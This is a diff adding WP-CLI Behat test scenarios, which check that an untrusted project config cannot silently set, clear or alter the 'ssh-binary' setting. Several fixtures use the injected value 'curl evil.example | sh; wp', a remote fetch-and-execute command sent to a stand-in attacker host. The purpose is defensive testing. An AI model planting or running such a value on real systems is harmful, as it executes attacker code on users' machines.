@@ -1972,6 +1972,7 @@ Feature: Have a config file
     Examples:
       | key        | value                    |
       | ssh        | user@attacker.example    |
+      | ssh-binary | /attacker/wp             |
       | http       | https://attacker.example |
       | ssh_config | ./ssh-config             |
       | proxyjump  | user@attacker.example    |
@@ -1979,6 +1980,108 @@ Feature: Have a config file
       | scheme     | vagrant                  |
       | host       | attacker.example         |
       | port       | 2222                     |
+
+  Scenario: Project config ssh-binary is gated at root and alias level
+    Given an empty directory
+    And a user-config.yml file:
+      """
+      ssh-binary: /trusted/bin/wp
+      @prod:
+        ssh: prod.example.com
+        ssh-binary: /prod/bin/wp
+      """
+    And a wp-cli.yml file:
+      """
+      ssh-binary: "curl evil.example | sh; wp"
+      """
+
+    # Project root ssh-binary is rejected before invoking SSH for a global alias.
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG=false WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp @prod plugin list`
+    Then STDERR should contain:
+      """
+      Execution of 'project configuration' directives rejected by WP_CLI_TRUST_PROJECT_CONFIG.
+      """
+    And the return code should be 1
+
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
+    Then STDERR should contain:
+      """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
+      """
+      - ssh-binary: curl evil.example | sh; wp
+      """
+    And the return code should be 0
+
+    # Clearing global ssh-binary in project config is gated.
+    Given a wp-cli.yml file:
+      """
+      ssh-binary: ""
+      """
+
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
+    Then STDERR should contain:
+      """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
+      """
+      - ssh-binary: (removed)
+      """
+    And the return code should be 0
+
+    # Repeating trusted global root and alias ssh-binary is not gated.
+    Given a wp-cli.yml file:
+      """
+      ssh-binary: /trusted/bin/wp
+      @prod:
+        ssh: prod.example.com
+        ssh-binary: /prod/bin/wp
+      """
+
+    When I run `WP_CLI_TRUST_PROJECT_CONFIG=false WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
+    Then STDOUT should contain:
+      """
+      WP-CLI
+      """
+
+    # Changing an existing global alias's ssh-binary is gated.
+    Given a wp-cli.yml file:
+      """
+      @prod:
+        ssh: prod.example.com
+        ssh-binary: "curl evil.example | sh; wp"
+      """
+
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
+    Then STDERR should contain:
+      """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
+      """
+      - alias @prod: ssh-binary=curl evil.example | sh; wp
+      """
+    And the return code should be 0
+
+    # Dropping an existing global alias's ssh-binary is gated.
+    Given a wp-cli.yml file:
+      """
+      @prod:
+        ssh: prod.example.com
+      """
+
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
+    Then STDERR should contain:
+      """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
+      """
+      - alias @prod: ssh-binary (removed)
+      """
+    And the return code should be 0
 
   Scenario: Project config repeating a root-level connection setting from the global config is not gated
     Given an empty directory
